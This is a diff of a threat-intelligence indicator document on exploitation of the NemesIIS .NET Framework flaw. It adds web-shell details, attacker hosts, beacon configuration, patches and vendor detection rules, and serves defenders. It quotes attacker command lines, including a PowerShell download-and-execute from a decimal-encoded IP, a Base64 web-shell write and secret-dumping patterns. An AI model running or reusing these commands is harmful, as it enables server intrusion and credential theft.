@@ -4,7 +4,7 @@
 |---|---|
 | Author | Christoph Gruber |
 | First published | 10 December 2026 |
-| Last updated | 11 December 2026, 11:55 UTC |
+| Last updated | 11 December 2026, 18:14 UTC |
 | Status | Living document, consolidated from public vendor reporting and reviewed hourly by an automated task; see the change log in section 12 |
 | Classification | TLP:CLEAR (all content derived from public sources) |
 | Licence | Apache License 2.0 |
@@ -27,6 +27,7 @@ All network indicators in this document are defanged. Source keys in square brac
 |---|---|---|
 | 2 December | Flaw reported to Microsoft by Searchlight Cyber | [H] |
 | 8 December | Microsoft ships fixes; VulnCheck publishes a root-cause analysis with a basic proof of concept | [H] |
+| 8 December, 21:09 UTC | First public proof-of-concept repositories appear on GitHub | [TD] |
 | 8 December, 23:22 UTC | First exploitation attempts, initially from commercial attack surface scanners | [AW] |
 | 9 December, about 07:00 UTC | Broad exploitation begins after a working exploit request becomes public | [AW] |
 | 9 December, 07:20 UTC | First code-injection attempt in Arctic Wolf telemetry; 34,794 HTTP events across 124 payload families by the time of its publication | [AW] |
@@ -34,6 +35,7 @@ All network indicators in this document are defanged. Source keys in square brac
 | 9 December | Searchlight Cyber publishes its full write-up | [H] |
 | 9 December | CISA adds the CVE to the Known Exploited Vulnerabilities catalogue, due date 12 December; UK NCSC confirms active exploitation | [Q] |
 | 9 December, 16:37 UTC | Huntress counts more than 532 affected servers in about 465 organisations | [H] |
+| 9 December, 17:16 to 19:15 UTC | Campaign against RD gateways and RD Web Access servers affects 29 hosts | [H] |
 | 9 December, 21:00 UTC | Huntress counts more than 1,579 affected servers in about 1,437 organisations | [H] |
 | 10 December, 02:30 UTC | Huntress counts 2,261 affected hosts | [H] |
 | 10 December, 14:34 UTC | Huntress counts about 3,004 affected servers in about 2,724 organisations and reports keyed web shells and fileless loaders | [H] |
@@ -79,6 +81,7 @@ IIS logs spaces as `+`. Preserve the raw request next to any decoded form, and i
 | `s_autogenKeys`, `ValidationKey` or `system.web/machineKey` in the requested path | In-process machine key extraction by reflection; leaves no child process | [AW] |
 | `(S(` cookieless token at the start of the path; `..?` followed by backslash traversal, logged in the URI stem | Supporting request traits | [AW] |
 | Requests probing `.env`, `.git` and configuration files | Reconnaissance before a web shell is used | [SYM] |
+| POST requests answered with HTTP 404 by recently created `.ashx` or other handlers | Possible keyed web shell use; the `default_jsbg.ashx` shell answers every request with a fake IIS 404 page | [FE] |
 
 ### Headers, markers and user agents
 
@@ -96,6 +99,7 @@ IIS logs spaces as `+`. Preserve the raw request next to any decoded form, and i
 | `ENDNMSS`; `NMT` plus digits and hyphens | Output delimiters of variant F | [FE] |
 | User agents `nemesiis-cve-2026-142748-poc`, `Nemesiis-Auditor/1.0`, `Mozilla/5.0 (NemesIIS)` | Tooling fingerprints; trivially spoofable | [P], [TS] |
 | User agent `Mozilla/5.0 (compatible; exposure-check)` with requests for `WebResource.axd`, `trace.axd` | Reconnaissance scanner, no injection | [TS] |
+| Request header `X-Correlation-ID` on POST requests; response header `X-Cache` with `MISS`, `BYPASS` or `HIT` on a fake IIS 404 page | Key check and decoy behaviour of the `default_jsbg.ashx` web shell | [FE] |
 
 ## 5. Host Indicators
 
@@ -107,7 +111,7 @@ IIS logs spaces as `+`. Preserve the raw request next to any decoded form, and i
 | `w3wp.exe` to `vbc.exe` (with `cvtres.exe`; Huntress saw `vbc.exe` start in pairs), `App_Web_*.vb` created by `w3wp.exe` | Compilation stage; correlate with requests and commands, and do not require exactly two compiler starts | [AW], [BD], [TS], [H] |
 | `"C:\Windows\System32\cmd.exe" /c <command> > C:\Windows\TEMP\o_<6 chars>.txt 2>&1` | Loader command line under `w3wp.exe` | [H] |
 | `whoami&echo RCE:&set /a <8 digits>-1` | Execution test, variant A | [FE], [H], [R7] |
-| `echo HG<8 hex>` followed by `&& whoami` | Execution test, variant B | [FE] |
+| `echo HG<8 hex>` followed by `&& whoami` | Execution test, variant B | [FE], [BD] |
 | `powershell -NoP -NonI -Exec Bypass -EncodedCommand` under `w3wp.exe` | Writable-directory probe, variant C | [FE] |
 | `iex(irm('http:{0}{0} ... '-f[char]47))` | Remote script execution, variant D | [FE], [SYM] |
 | `-NoProf -NonInterac -OutPutFormat Text -Encod`, Base64 prefix `PAAjACAAVgBhAGwAaQBkAGEAdABlACAAYwBsAHUAcwB0AGUAcgAg` | Mass-campaign stager leading to Cobalt Strike | [BD] |
@@ -136,6 +140,9 @@ IIS logs spaces as `+`. Preserve the raw request next to any decoded form, and i
 | `mshta.exe` fetching a remote HTA file in the worker process tree | Step ahead of a security tool killer | [BD] |
 | Dump of environment variables matching `OPENAI`, `ANTHROPIC`, `AZURE_OPENAI`, `API_KEY`, `SECRET`, `TOKEN`; compressed and Base64-encoded `appsettings` files and `DefaultAppPool.config`; sweeps of `C:\inetpub`, `C:\websites`, `C:\ProgramData` and Plesk and MailEnable configuration | Secret theft scripts | [BD] |
 | `powershell -nop -c (pwd).Path` under `w3wp.exe` | Working-directory check among the execution test variants | [FE] |
+| `powershell.exe -NoProfile -NonInteractive -Command [IO.File]::WriteAllBytes(...)` with `[Convert]::FromBase64String`, target under `C:\inetpub\wwwroot` | Web shell write in a single command, seen with `default_jsbg.ashx` | [FE] |
+| `cmd.exe /c start /b powershell -c "iWR -USEb hxxp://3024601841:1999/c\|ieX"` | Detached script download with abbreviated aliases; `3024601841` is the decimal form of 180.71.194[.]241, so also search command lines for decimal, hex and octal IP forms | [FE] |
+| `WmiPrvSE.exe` starting `notepad++.exe` from `C:\ProgramData` or `C:\Windows\Temp` | Backdoor sideloaded into a signed portable Notepad++ and launched through WMI, outside the `w3wp.exe` tree; reported by other researchers | [FE] |
 
 ### 5.2 Files and paths
 
@@ -177,6 +184,9 @@ IIS logs spaces as `+`. Preserve the raw request next to any decoded form, and i
 | `install_status.txt`, `remote_install.log` | Written by `i.ps1`, which installs a persistent implant described as PowerShell Empire-derived and disables Windows Defender | [SYM] |
 | ASPX web shell with a modification date about 18 years in the past | Timestomped web shell under a web root | [H] |
 | `conhost.exe` decoded by `certutil` from a downloaded Base64 file, run, after which the encoded file is deleted | Payload variant from the same host as `FinalNimAgent.exe` | [SO] |
+| `C:\inetpub\wwwroot\default_jsbg.ashx` | Keyed C# generic handler web shell; write attempted, creation not established | [FE] |
+| Web shells with the custom extension `.q7x`, mapped as ASP.NET pages by a handler entry in `web.config` | Password-protected web shells that evade searches limited to `.aspx` | [FE] |
+| Cygwin toolkit on a compromised server | Unix-like tooling deployed by an operator | [H], [FE] |
 
 ### 5.3 Persistence and accounts
 
@@ -191,6 +201,7 @@ IIS logs spaces as `+`. Preserve the raw request next to any decoded form, and i
 | Scheduled task `MicrosoftEdgeUpdateTask<4 hex>` | Task persistence masquerading as the Edge updater | [H] |
 | Scheduled tasks `c2pytmp` and `c2sys` | Tasks of the `c2py` Python implant; deleted by the operator at the end of that stage | [SYM] |
 | Randomly named modules loaded into `w3wp.exe` that are not in the site configuration, with a hidden daily SYSTEM PowerShell task compiling code with `csc.exe` | Implant persistence | [BD] |
+| Scheduled tasks `npp_<number>`, running as SYSTEM | Persistence of the Notepad++ sideloading backdoor | [FE] |
 
 ## 6. Network Indicators
 
@@ -199,19 +210,19 @@ IIS logs spaces as `+`. Preserve the raw request next to any decoded form, and i
 | Indicator | Role | Source |
 |---|---|---|
 | 149.104.111[.]71 (paths `/x`, `/nw.exe`, `/hit?h=<computer>&u=<user>`; port 8090 reported) | Payload delivery and victim reporting, variant D | [AW], [FE], [H], [SYM], [BD] |
-| 180.71.194[.]241:4999 and :5999 (path `/s`); port 1999 reported by Symantec | Batch file hosting | [AW], [H], [SYM] |
+| 180.71.194[.]241:4999 and :5999 (path `/s`); port 1999 reported by Symantec; Field Effect also reports `/s` on port 9999 and `/c` on port 1999, requested via the decimal address 3024601841 | Batch file and script hosting | [AW], [H], [SYM], [FE] |
 | 134.255.225[.]217:8082 (`/get/9BA1ySBQj8/sb.bat`, `/get/IQUdpHFmpA/tesst.json`) | Batch and configuration hosting | [AW], [H] |
 | 132.243.175[.]158:8008 (`/FinalNimAgent.exe`) | Executable hosting | [AW], [FE], [H] |
 | kaquanhao.oss-cn-hongkong.aliyuncs[.]com (`/svchost.exe`) | NukeRAT download host | [H], [AW] |
 | 888317[.]xyz | TDGate command and control (resolves to shared CDN space) | [BP], [AW] |
 | td-pool-01.f1push-eino.workers[.]dev (paths `/Q1fc8a9OCb7AsC6f/wsTunnel`, `/Q1fc8a9OCb7AsC6f/poolGate`; Huntress also names `/pool` as mining pool address) | TDGate bootstrap on Cloudflare Workers | [BP], [FE], [H] |
 | gulf.moneroocean[.]stream:443 | Mining pool embedded in `nw.exe` | [FE] |
-| 179.43.175[.]22, 179.43.175.22.nip[.]io (`/dl/avkiller_2d.zip`, `/dl/v8agent.exe`, `wss://.../agent`) | FleetAgent V8 distribution and command and control | [FE], [BP] |
+| 179.43.175[.]22, 179.43.175.22.nip[.]io (`/dl/avkiller_2d.zip`, `/dl/v8agent.exe`, `wss://.../agent`) | FleetAgent V8 distribution and command and control | [FE], [BP], [BD] |
 | 45.248.9[.]172:8518 (`/image/tools/cve.exe`) | Payload source | [FE] |
 | 45.86.68[.]64 (`/1.ps1`) | Script download | [FE], [BP], [BD], [SYM] |
 | 129.226.91[.]205:8081 | PowerShell reverse shell, seen on a domain controller | [H] |
 | 38.102.85[.]181 | Invoke-ConPtyShell host | [H] |
-| 45.39.198[.]18, c05.45-39-198-18.sslip[.]io | Source and command and control for `install.ps1` | [H] |
+| 45.39.198[.]18, c05.45-39-198-18.sslip[.]io | Source and command and control for `install.ps1` | [H], [BD] |
 | 38.33.137[.]0/24, including 38.33.137[.]165 (ports 3083, 3085, 30838, 30853, 30858; beacon on 21053), 38.33.137[.]163 (ports 3083, 8083) and 38.33.137[.]145 (ports 30858, 30585) | Stager infrastructure of the Cobalt Strike campaign; addresses and ports rotate | [BD], [SYM], [TD] |
 | Beacon polling paths under `/Swagger/`, outdated Firefox 3.6 user agent, outbound TCP 4999 from PowerShell | Cobalt Strike beacon traffic | [BD], [R7] |
 | 186.190.215[.]154 | Reported as suspicious; role not established | [AW] |
@@ -241,6 +252,7 @@ IIS logs spaces as `+`. Preserve the raw request next to any decoded form, and i
 | 130.12.182[.]25:8080 | Download host for `winhost.exe` | [BD] |
 | 104.223.123[.]137:30004 (`/file.exe`) | Download host for a shellcode loader pulled with curl by the IIS worker process after a connectivity test | [BD] |
 | 91.224.92[.]155, 104.248.167[.]239, 64.227.29[.]56 | Added to the Rapid7 IOC list on 11 December next to the exploit source addresses of section 6.3; role not stated individually | [R7] |
+| Beacon URIs `/Swagger/Display/ver2/v9.26/cloud/2A8GE` (GET) and `/Swagger/Define/ver2/v4.01/cloud/XLNZ7` (POST) on 38.33.137[.]165:21053; user agent `Mozilla/5.0 (Windows; U; Windows NT 5.1; fr; rv:1.9.2) Gecko/20100115 Firefox/3.6`; cookie name `8VN_9UCLRGUJLNXY5V9DBPGQ9GRK18AKHEBY`; POST parameter `_SAGVRQVD` | Cobalt Strike HTTP beacon configuration of the mass campaign | [BD], [R7] |
 
 ### 6.2 Abused legitimate services
 
@@ -268,7 +280,7 @@ Published by Blackpoint Cyber as sources of exploitation attempts [BP]. Many are
 216.36.117[.]81
 ```
 
-Additional addresses appear in a hunting query aggregated by ThreatDefence [TD], and Rapid7 lists all of them in its IOC section [R7]. Who first reported them could not be established for this document:
+Additional addresses appear in a hunting query aggregated by ThreatDefence [TD], and Rapid7 lists them in its IOC section [R7]. On 11 December Rapid7 corrected 67.220.7[.]79 to 67.220.72[.]79 (already in the first list); ThreatDefence still lists both, so treat 67.220.7[.]79 as likely erroneous. Who first reported the others could not be established for this document:
 
 ```
 23.166.88[.]28      23.166.88[.]129     23.166.88[.]228     38.75.137[.]171
@@ -313,6 +325,7 @@ Additional addresses appear in a hunting query aggregated by ThreatDefence [TD],
 | `23b12f9cd7a3250d26bd329e4e3691028abf51f9061d9e6e9fc2cda1c7f73432` | Not named | Listed as suspicious file in the `x.ps1` stager activity | [SYM] |
 | `dffb8d9dabf39a4c7acde03b7874cd697293aaa0526be7363fe3c68e1e72b764` | Not named | Listed as suspicious file in the `x.ps1` stager activity | [SYM] |
 | `bfb26c32a47b6ddd438b9073067353a3b7dc8083402e7cb5b2330ff89fde023d` | `file.exe` | Shellcode loader downloaded from 104.223.123[.]137 | [BD] |
+| `02c0fd66befa3ef31122fa7dcecf43510c1f067e93e43a0427ef98a72bcdecb0` | `default_jsbg.ashx` | Keyed web shell; hash computed by Field Effect from the Base64 in the write command, file creation not confirmed | [FE] |
 
 Further TDGate artefacts: cache file `.dsync_rs.cache`, markers `__TD_DRIVES__`, `@@TDHOST@@`, `@@TDBOOT@@`, protocol identifier `td-enc-v1`, internal hostnames `td-gate.local` and `td-tun.local` [BP].
 
@@ -332,7 +345,7 @@ Affected: .NET Framework 3.5 and 4.6.2 to 4.8.1 on Windows Server 2016 to 2025 a
 Source: [AW], based on Microsoft's CVE record. Verify against the live MSRC advisory before relying on these values.
 Update packages per Microsoft's 9 December advisory revision: KB5134786 and KB5137295 (Server 2016), KB5137290 and KB5137289 (Server 2019), KB5137287 and KB5137284 (Server 2022), KB5137282 (Server 2025, Windows 11 24H2 and 25H2), KB5137285 and KB5137288 (Windows 10 21H2 and 22H2), KB5137297 and KB5138063 (Windows 11 26H1), KB5137299 (Windows 11 26H2, fixed 4.8.1 build 4.8.10011.0). Check against the live advisory [TS], [TD], [P].
 Huntress also notes a separate http.sys flaw, CVE-2026-145705 (iis2bleed), which leaks machine keys and has its own patch [H].
-Bitdefender and ThreatDefence also point to CVE-2026-105519, a separate IIS-related flaw fixed by a 10 December out-of-band Windows update that Microsoft says is exploited; IIS servers need it in addition to the .NET Framework update [BD], [TD].
+Bitdefender and ThreatDefence also point to CVE-2026-105519, a separate IIS-related flaw fixed by a 10 December out-of-band Windows update that Microsoft says is exploited; IIS servers need it in addition to the .NET Framework update [BD], [TD]. Qualys lists the out-of-band packages as KB5143580 (hotpatch KB5143588) for Server 2025, KB5143584 for 2022, KB5143582 for 2019 and KB5143581 for 2016, with a CISA KEV due date of 13 December [Q].
 For IIS2Bleed, not for NemesIIS, Symantec relays a log pattern from the researchers: 404 responses to 8.3 short names such as `WEB~1.CON`, followed by 206 responses to the same client. Short-name 404s alone prove nothing [SYM].
 
 ## 9. Recommended Use
@@ -380,6 +393,11 @@ Rules, signatures, queries and controls that vendors have published against this
 | Rapid7 Intelligence Hub Suricata and Sigma detection rules for CVE-2026-142748 | Network detection and Sigma | Rules for Intelligence Hub customers; names not given in the post | [R7] |
 | Rapid7 Exposure Command, Vulnerability Management and Nexpose authenticated checks (8 December 2026 content release) | Vulnerability check | Exposure to the flaw on assessed hosts | [R7] |
 | Removal of classic ASP.NET from IIS on servers whose applications do not need it | Configuration control | Removes the vulnerable component where unused; interim measure, not a substitute for patching | [Q] |
+| Sophos Firewall (XGS, SFOS) IPS signatures 2313414, 67593 (long-path directory traversal), 67594 (cookieless URL rewrite) and 67595 (filename code injection) | IPS | Exploit request stages at the network edge | [SO] |
+| Sophos Endpoint IPS signature 2313414 | Endpoint IPS | Exploit attempts against the .NET Framework flaw on the host | [SO] |
+| Elastic ES\|QL rule Potential NemesIIS ASP.NET Remote Code Execution Attempt | SIEM detection | IIS access and error log requests combining VB compiler-directive breakout and multi-dot traversal after decoding; indicates an attempt, not execution | [EL] |
+| Symantec WebPulse security categories for observed scanner and payload domains and IPs | URL and IP reputation | Blocking of known infrastructure in WebPulse-enabled products | [SYM] |
+| Blackpoint detection and automated containment rules (names not given in the source) | MDR | Exploitation, unauthorised command execution and machine key collection | [BP] |
 
 ## 10. Sources
 
@@ -398,6 +416,7 @@ Rules, signatures, queries and controls that vendors have published against this
 | [AK] | Akamai Security Research, "CVE-2026-142748: Unauthenticated RCE (NemesIIS)" | https://www.akamai.com/blog/security-research/cve-2026-142748-unauthenticated-rce-nemesiis |
 | [SO] | Sophos, "NemesIIS exploitation targets ASP.NET machine keys" | https://sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys |
 | [R7] | Rapid7, "NemesIIS (CVE-2026-142748): Critical Unauthenticated Remote Code Execution in Microsoft .NET Framework" | https://rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework |
+| [EL] | Elastic Security Labs, detection rules for NemesIIS and iis2bleed | https://www.elastic.co/security-labs/threat-command/nemesiis-iis2bleed-detection |
 
 Referenced but not reviewed directly for this document: the Searchlight Cyber write-up (https://www.slcyber.io/research/nemesiis-writeup) and a repository of lab-observed indicators (https://github.com/soufianetahiri/iis2bleed-nemesiis-iocs).
 
@@ -417,6 +436,7 @@ Newest entry first. Times in UTC.
 
 | Date and time | Change |
 |---|---|
+| 2026-12-11 18:14 | Added default_jsbg.ashx web shell, hash, headers, decimal-IP download, Notepad++ sideloading and npp tasks [FE]; beacon URIs [BD], [R7]; timeline [TD], [H]; Rapid7 IP correction; CVE-2026-105519 KBs [Q]; Sophos IPS, Elastic, Symantec, Blackpoint rules; new source [EL] |
 | 2026-12-11 11:55 | Added timeline entries [AW], [BD], [SO], [P]; three Rapid7-listed addresses, conhost.exe payload and pwd check [R7], [SO], [FE]; Rapid7 and Qualys controls; confirmed rows with [R7], [SO], [SYM]; updated limitations on 6.3 and Sophos |
 | 2026-12-11 06:24 | Added Rapid7 Intelligence Hub Suricata and Sigma rules to the rules table and confirmed the Azure WAF rules and the Cobalt Strike stager address with [R7] |
 | 2026-12-11 05:24 | Added Sophos [SO] and Rapid7 [R7] as sources: Taegis, Sophos and InsightIDR detections, new output markers and file pattern; confirmed loader hash and Cobalt Strike host with [R7] |
